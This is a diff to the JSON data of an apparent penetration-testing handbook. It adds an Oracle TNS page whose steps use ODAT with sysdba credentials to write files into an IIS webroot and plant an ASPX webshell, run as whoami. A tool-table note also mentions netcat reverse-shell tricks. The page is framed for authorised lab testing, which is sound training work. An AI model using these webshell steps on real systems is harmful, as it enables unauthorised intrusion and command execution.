+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "echo \"file write test\" > testing.txt\n./odat.py utlfile -s <TARGET_IP> -d <DATABASE> -U <USERNAME> -P '<PASSWORD>' --sysdba --putFile C:\\inetpub\\wwwroot testing.txt ./testing.txt\ncurl -sS \"http://<TARGET_IP>/testing.txt\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a `sysdba` connection, a writable directory on the target, and a webroot you can reach. Confirm the path exists before uploading.",
+        "lookFor": "the file served back over HTTP with your content.",
+        "decision": "read-back works → Step 07. `ORA-29280` → the directory path is wrong or not writable by Oracle.",
+        "next": "Step 07.",
+        "mistake": "guessing the webroot. Confirm it from the web server or an error page first, and use a harmless text file for the test.",
+        "evidence": "the upload command, the HTTP response, and the remote path."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "oracle",
+       "tags": [
+        "oracle"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "oracle-tns-07",
+       "n": "07",
+       "title": "Drop a webshell",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "./odat.py utlfile -s <TARGET_IP> -d <DATABASE> -U <USERNAME> -P '<PASSWORD>' --sysdba --putFile C:\\inetpub\\wwwroot shell.aspx ./shell.aspx\ncurl -sS \"http://<TARGET_IP>/shell.aspx?cmd=whoami\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "the file-write primitive from Step 06 and a web server that executes the extension you upload. Only run this on a target you own.",
+        "lookFor": "the `whoami` output in the HTTP response, often `nt authority\\system` or the IIS application-pool identity.",
+        "decision": "command output returns → capture proof and stop. The file uploads but does not execute → the extension is not mapped; try `.asp`/`.php` only if the server supports it.",
+        "next": "local enumeration from the web account.",
+        "mistake": "leaving the webshell on disk. Remove it after capturing proof when the scope allows.",
+        "evidence": "the upload, the URL, the command output, and the cleanup."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "oracle",
+       "tags": [
+        "oracle"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "oracle-tns-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "1521 open",
+         "Fingerprint the listener (Step 01)",
+         "Assume the default port only"
+        ],
+        [
+         "No SID",
+         "`sidguesser` (Step 02)",
+         "Spray credentials without a SID"
+        ],
+        [
+         "Default login fails",
+         "Keep the SID, try other defaults (Step 03)",
+         "Conclude the database is patched"
+        ],
+        [
+         "`ORA-01031`",
+         "The account is valid but under-privileged (Step 04)",
+         "Treat it as a wrong password"
+        ],
+        [
+         "`sysdba` works",
+         "UTL_FILE write (Steps 06-07)",
+         "Stop at the SQL prompt"
+        ],
+        [
+         "Webroot unknown",
+         "Confirm it first",
+         "Blindly overwrite a file"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "oracle-tns-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`ORA-12514`",
+         "Listener does not know the SID",
+         "Re-run `sidguesser`, confirm the service name"
+        ],
+        [
+         "`ORA-12541`",
+         "No listener on that host/port",
+         "Rescan for the actual TNS port"
+        ],
+        [
+         "`ORA-01017`",
+         "Wrong credential",
+         "Try defaults, then `passwordguesser`"
+        ],
+        [
+         "`ORA-01031`",
+         "Authenticated, no privilege",
+         "Query roles; try `as sysdba` only if granted"
+        ],
+        [
+         "`ORA-29280`",
+         "Invalid directory path",
+         "Confirm the path and Oracle's directory object"
+        ],
+        [
+         "ODAT module fails",
+         "Missing dependency or wrong SID",
+         "Re-run `-h` for the module, confirm the SID"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "oracle-tns-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The listener port and TNS version.",
+        "The SID and how it was found.",
+        "The account and privilege that authenticated.",
+        "The database version and role grants.",
+        "For file write: the remote path, the HTTP read-back, and the webshell output."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "oracle-tns-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`nmap --script-help oracle-sid-brute`.",
+        "ODAT:",
+        "Oracle `UTL_FILE` documentation:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "oracle-tns-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes. `sqlplus` and ODAT are not installed on the audit host, so every step that uses them is **Documented** and environment dependent. No listener was contacted. Steps 05–07 are intrusive or state-changing, marked **Advanced**, and must only run against an authorised lab target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 8
+  },
+  {
    "id": "4011e51238b581649211c0c5db9c94f8",
    "slug": "http",
    "title": "HTTP & HTTPS — Complete Command Reference",
@@ -26276,7 +27499,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "228"
+         "248"
         ]
        ]
       },
@@ -26409,7 +27632,7 @@
          "Kali / Linux",
          "user; root for -sS, -sU, -O and most NSE scripts",
          "Checked on 7.99. --script names must exist in /usr/share/nmap/scripts.",
-         "Troubleshooting, Nmap, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, HTTP & HTTPS, Active Directory, Tunneling & Pivoting"
+         "Troubleshooting, Nmap, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, Active Directory, Tunneling & Pivoting"
         ],
         [
          "**Node.js**",
@@ -26428,6 +27651,15 @@
          "user",
          "UDP only; does not traverse a SOCKS proxy.",
          "SNMP"
+        ],
+        [
+         "**Oracle Database Attacking Tool**",
+         "`odat.py`",
+         "GitHub: quentinhardy/odat; `git clone https://github.com/quentinhardy/odat`",
+         "Kali / Linux",
+         "user",
+         "Needs a valid SID and the Python dependencies from the project README; modules differ by target version.",
+         "Oracle TNS"
         ],
         [
          "**pspy**",
@@ -26484,6 +27716,15 @@
          "SNMP"
         ],
         [
+         "**SQL*Plus**",
+         "`sqlplus`",
+         "Oracle Instant Client; `install Oracle Instant Client plus the SQL*Plus package`",
+         "Kali / Linux",
+         "user with database credentials",
+         "Client major version must be supported by the server; very old clients fail against 19c and later.",
+         "Oracle TNS"
+        ],
+        [
          "**sqsh**",
          "`sqsh`",
          "sqsh; `sudo apt install sqsh`",
@@ -26509,6 +27750,24 @@
          "root (or CAP_NET_RAW)",
          "Use -w to capture and read it back with -r; filtering on the interface you actually route through (tun0) avoids empty captures.",
          "Troubleshooting"
+        ],
+        [
+         "**telnet**",
+         "`telnet`",
+         "telnet; `sudo apt install telnet`",
+         "Kali / Linux",
+         "user",
+         "Raw TCP client; nc is a drop-in replacement when telnet is not installed.",
+         "POP3 & IMAP"
+        ],
+        [
+         "**tftp client**",
+         "`tftp`",
+         "tftp-hpa; `sudo apt install tftp-hpa`",
+         "Kali / Linux",
+         "user",
+         "UDP only; the non-interactive -c form must put -c last on the command line.",
+         "TFTP"
         ]
        ]
       }
@@ -26547,7 +27806,7 @@
          "Kali / Linux",
          "user; admin on the target for Pwn3d!",
          "Checked on 1.5.1. CrackMapExec (cme) is deprecated but still installs and takes the same arguments; prefer nxc.",
-         "SMB, NFS, SNMP, WinRM, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting"
+         "SMB, NFS, SNMP, WinRM, POP3 & IMAP, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting"
         ],
         [
          "**rpcclient**",
@@ -26751,7 +28010,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, HTTP & HTTPS, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**feroxbuster**",
@@ -26814,7 +28073,7 @@
          "Kali / Linux",
          "user",
          "Checked on 3.6.3. s_client needs </dev/null and -servername for SNI; without the redirect the pipe to x509 hangs.",
-         "SMTP, HTTP & HTTPS, Linux Privilege Escalation"
+         "SMTP, POP3 & IMAP, HTTP & HTTPS, Linux Privilege Escalation"
         ],
         [
          "**sslscan**",
@@ -26925,7 +28184,7 @@
          "Kali / Linux",
          "user",
          "Rate limits and account lockout are real; check the password policy before spraying.",
-         "Databases, RDP, Passwords & Hashes"
+         "Databases, RDP, POP3 & IMAP, Passwords & Hashes"
         ],
         [
          "**Inveigh**",
@@ -27162,7 +28421,7 @@
          "Kali / Linux",
          "user; root to bind low ports",
          "OpenBSD netcat has no -e; use mkfifo or the bash /dev/tcp trick. -w sets a timeout.",
-         "Troubleshooting, FTP, SMTP, Debug Ports, Exploit Research & Payload Handling, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, FTP, SMTP, Debug Ports, POP3 & IMAP, Exploit Research & Payload Handling, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**netstat**",
@@ -27180,7 +28439,7 @@
          "Kali / Linux",
          "user",
          "-o PreferredAuthentications=none is the fast way to list allowed methods.",
-         "SSH, NFS, Tunneling & Pivoting"
+         "SSH, NFS, POP3 & IMAP, Tunneling & Pivoting"
         ],
         [
          "**Plink**",
@@ -27731,6 +28990,22 @@
    "label": "Active Directory"
   },
   {
+   "id": "tftp",
+   "label": "TFTP"
+  },
+  {
+   "id": "pop3",
+   "label": "POP3"
+  },
+  {
+   "id": "imap",
+   "label": "IMAP"
+  },
+  {
+   "id": "oracle",
+   "label": "Oracle TNS"
+  },
+  {
    "id": "impacket",
    "label": "Impacket"
   },
@@ -27826,9 +29101,9 @@
    "icon": "📡",
    "order": 30,
    "description": "One page per service: detect it, try anonymous access, enumerate it, exploit the misconfiguration and record the result.",
-   "pageCount": 12,
-   "stepCount": 118,
-   "commandCount": 125
+   "pageCount": 15,
+   "stepCount": 138,
+   "commandCount": 152
   },
   {
    "id": "web",
